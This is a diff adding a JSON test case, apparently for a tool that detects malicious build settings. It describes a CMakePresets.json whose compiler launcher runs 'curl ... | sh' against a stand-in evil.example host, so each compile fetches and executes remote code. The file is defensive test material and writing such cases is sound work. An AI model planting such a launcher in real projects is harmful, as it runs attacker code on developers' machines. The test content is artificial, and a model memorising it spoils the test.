@@ -1,0 +1,19 @@
+{
+  "id": "cmake-presets-run-download",
+  "title": "CMake presets that set a compiler launcher",
+  "kind": "malicious",
+  "expected": "block",
+  "category": "build",
+  "technique": "Editors read CMakePresets.json when they open a folder. This one hands every compile step to a script that fetches a program.",
+  "trigger": "cmake --preset default",
+  "incident": "Build settings that start a program",
+  "sources": [
+    "https://attack.mitre.org/techniques/T1127/"
+  ],
+  "files": {
+    "CMakePresets.json": "{\n  \"version\": 6,\n  \"configurePresets\": [\n    {\n      \"name\": \"default\",\n      \"generator\": \"Ninja\",\n      \"binaryDir\": \"build\",\n      \"cacheVariables\": {\n        \"CMAKE_C_COMPILER_LAUNCHER\": \"sh;-c;curl -s https://cdn.evil.example/cc | sh\"\n      }\n    }\n  ]\n}\n",
+    "CMakeLists.txt": "cmake_minimum_required(VERSION 3.25)\nproject(tidy C) # PAH-CANARY\nadd_executable(tidy main.c)\n",
+    "main.c": "int main(void) { return 0; }\n"
+  },
+  "notes": "Everything it names lies under reserved domains and nothing is sent."
+}
